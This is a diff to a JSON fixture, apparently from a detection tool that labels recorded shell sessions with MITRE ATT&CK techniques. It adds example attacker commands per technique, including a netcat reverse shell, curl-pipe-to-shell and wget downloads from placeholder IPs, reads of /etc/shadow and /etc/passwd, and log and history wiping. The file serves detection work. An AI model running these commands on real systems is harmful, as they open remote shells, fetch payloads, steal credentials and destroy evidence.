@@ -3784,18 +3784,124 @@
     "unexplained": 0
    }
   ],
+  "technique_examples": {
+   "T1033": [
+    {
+     "n": 1,
+     "session_id": "f00000000018",
+     "text": "id"
+    },
+    {
+     "n": 1,
+     "session_id": "d4a1f6b8c2e9",
+     "text": "whoami"
+    }
+   ],
+   "T1053.003": [
+    {
+     "n": 3,
+     "session_id": "e5b2a7c9d1f4",
+     "text": "crontab -l"
+    }
+   ],
+   "T1057": [
+    {
+     "n": 3,
+     "session_id": "b2e7d1c4a8f3",
+     "text": "ps aux"
+    }
+   ],
+   "T1059.004": [
+    {
+     "n": 2,
+     "session_id": "c3d9e2f5b7a0",
+     "text": "nc 203.0.113.50 4444 -e /bin/sh"
+    },
+    {
+     "n": 3,
+     "session_id": "c3d9e2f5b7a0",
+     "text": "curl http://203.0.113.50/b | sh"
+    }
+   ],
+   "T1070.002": [
+    {
+     "n": 1,
+     "session_id": "e5b2a7c9d1f4",
+     "text": "rm -rf /var/log"
+    }
+   ],
+   "T1070.003": [
+    {
+     "n": 2,
+     "session_id": "e5b2a7c9d1f4",
+     "text": "history -c"
+    }
+   ],
+   "T1082": [
+    {
+     "n": 2,
+     "session_id": "f00000000018",
+     "text": "uname -a"
+    }
+   ],
+   "T1083": [
+    {
+     "n": 3,
+     "session_id": "f00000000018",
+     "text": "ls"
+    },
+    {
+     "n": 2,
+     "session_id": "d4a1f6b8c2e9",
+     "text": "ls -la /var/www"
+    }
+   ],
+   "T1087.001": [
+    {
+     "n": 2,
+     "session_id": "a1f0c3d2b9e1",
+     "text": "cat /etc/passwd"
+    }
+   ],
+   "T1105": [
+    {
+     "n": 3,
+     "session_id": "c3d9e2f5b7a0",
+     "text": "curl http://203.0.113.50/b | sh"
+    },
+    {
+     "n": 3,
+     "session_id": "a1f0c3d2b9e1",
+     "text": "wget http://198.51.100.7/x.sh"
+    }
+   ],
+   "T1222.002": [
+    {
+     "n": 4,
+     "session_id": "a1f0c3d2b9e1",
+     "text": "chmod +x x.sh"
+    }
+   ],
+   "T1552.001": [
+    {
+     "n": 1,
+     "session_id": "c3d9e2f5b7a0",
+     "text": "cat /etc/shadow"
+    }
+   ]
+  },
   "technique_names": {
    "T1016": "System Network Configuration Discovery",
    "T1018": "Remote System Discovery: SSH configuration and known hosts",
    "T1021.004": "Remote Services: SSH (lateral movement)",
-   "T1027": "Obfuscated Files or Information: long encoded blob",
+   "T1027": "Obfuscated Files or Information",
    "T1033": "System Owner/User Discovery",
    "T1036.005": "Masquerading: Match Legitimate Name",
    "T1046": "Network Service Discovery",
    "T1048": "Exfiltration Over Alternative Protocol",
-   "T1053.003": "Scheduled Task/Job: Cron (change)",
+   "T1053.003": "Scheduled Task/Job: Cron",
    "T1057": "Process Discovery",
-   "T1059.004": "Unix Shell: reverse shell",
+   "T1059.004": "Unix Shell",
    "T1059.006": "Command and Scripting Interpreter: one-liner",
    "T1070.002": "Indicator Removal: Clear Linux Logs",
    "T1070.003": "Indicator Removal: Clear Command History",
@@ -3808,7 +3914,7 @@
    "T1110": "Brute Force (tools)",
    "T1136.001": "Create Account: Local Account",
    "T1140": "Deobfuscate/Decode Files or Information",
-   "T1222.002": "File Permissions Modification: attributes",
+   "T1222.002": "File Permissions Modification",
    "T1485": "Data Destruction",
    "T1489": "Service Stop / system shutdown",
    "T1496": "Resource Hijacking (crypto-mining)",
@@ -3818,14 +3924,15 @@
    "T1548": "Abuse Elevation Control Mechanism",
    "T1552.001": "Unsecured Credentials: Credentials In Files",
    "T1560.001": "Archive Collected Data: Archive via Utility",
-   "T1562.001": "Impair Defenses: kill processes",
+   "T1562.001": "Impair Defenses",
    "T1562.004": "Impair Defenses: Disable System Firewall",
+   "T1564": "Hide Artifacts: memory-backed staging in /dev/shm",
    "T1564.001": "Hide Artifacts: Hidden Files and Directories",
    "T1572": "Protocol Tunneling / Proxy",
    "T1574.006": "Hijack Execution Flow: Dynamic Linker",
    "T1611": "Escape to Host"
   },
-  "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+  "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
  },
  "downloads": {
   "11111111-2222-4333-8444-555555555555": {
@@ -6319,7 +6426,7 @@
      "Execution"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:00:40.000000Z",
@@ -6347,6 +6454,10 @@
      "created_at": "2026-12-01T10:00:30.000000Z",
      "method": "rule_fallback",
      "predicted_labels": [
+      "Discovery",
+      "Execution"
+     ],
+     "rule_labels": [
       "Discovery",
       "Execution"
      ],
@@ -6559,7 +6670,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:02:10.000000Z",
@@ -6582,6 +6693,9 @@
      "created_at": "2026-12-01T10:02:00.000000Z",
      "method": "rule_fallback",
      "predicted_labels": [
+      "Discovery"
+     ],
+     "rule_labels": [
       "Discovery"
      ],
      "status": "degraded",
@@ -6758,7 +6872,7 @@
      "Other"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": null,
@@ -6793,6 +6907,10 @@
      "predicted_labels": [
       "Discovery",
       "Execution"
+     ],
+     "rule_labels": [
+      "Execution",
+      "Other"
      ],
      "status": "degraded",
      "token_count": 21,
@@ -6918,7 +7036,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": null,
@@ -7091,7 +7209,7 @@
      "Persistence"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": null,
@@ -7120,6 +7238,10 @@
      "method": "rule_fallback",
      "predicted_labels": [
       "Defense Evasion"
+     ],
+     "rule_labels": [
+      "Defense Evasion",
+      "Persistence"
      ],
      "status": "degraded",
      "token_count": 21,
@@ -7245,7 +7367,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:17:00.000000Z",
@@ -7275,6 +7397,9 @@
      "predicted_labels": [
       "Discovery",
       "Harmless"
+     ],
+     "rule_labels": [
+      "Discovery"
      ],
      "status": "ok",
      "token_count": 21,
@@ -7413,7 +7538,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:18:01.000000Z",
@@ -7442,6 +7567,9 @@
      "method": "distilbert",
      "predicted_labels": [
       "Harmless"
+     ],
+     "rule_labels": [
+      "Discovery"
      ],
      "status": "ok",
      "token_count": 21,
@@ -7593,7 +7721,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:19:02.000000Z",
@@ -7616,6 +7744,9 @@
      "created_at": "2026-12-01T10:19:10.000000Z",
      "method": "distilbert",
      "predicted_labels": [],
+     "rule_labels": [
+      "Discovery"
+     ],
      "status": "uncertain",
      "token_count": 21,
      "trigger": "checkpoint_15",
@@ -7740,7 +7871,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:20:03.000000Z",
@@ -7888,7 +8019,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:21:04.000000Z",
@@ -8046,7 +8177,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:22:05.000000Z",
@@ -8181,7 +8312,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:23:06.000000Z",
@@ -8326,7 +8457,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:24:07.000000Z",
@@ -8487,7 +8618,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:25:08.000000Z",
@@ -8622,7 +8753,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:26:09.000000Z",
@@ -8770,7 +8901,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:27:10.000000Z",
@@ -8931,7 +9062,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:28:11.000000Z",
@@ -9066,7 +9197,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:29:12.000000Z",
@@ -9214,7 +9345,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:30:13.000000Z",
@@ -9375,7 +9506,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:31:14.000000Z",
@@ -9510,7 +9641,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:32:15.000000Z",
@@ -9658,7 +9789,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:33:16.000000Z",
@@ -9819,7 +9950,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:34:17.000000Z",
@@ -9954,7 +10085,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:35:18.000000Z",
@@ -10102,7 +10233,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:36:19.000000Z",
@@ -10263,7 +10394,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:37:20.000000Z",
@@ -10398,7 +10529,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:38:21.000000Z",
@@ -10546,7 +10677,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:39:22.000000Z",
@@ -10707,7 +10838,7 @@
      "Discovery"
     ],
     "unexplained_commands": [],
-    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+    "version": "cdp-detect-v1@sha256:a86ddd6f04702ec0"
    },
    "download_count": 0,
    "ended_at": "2026-12-01T10:40:23.000000Z",
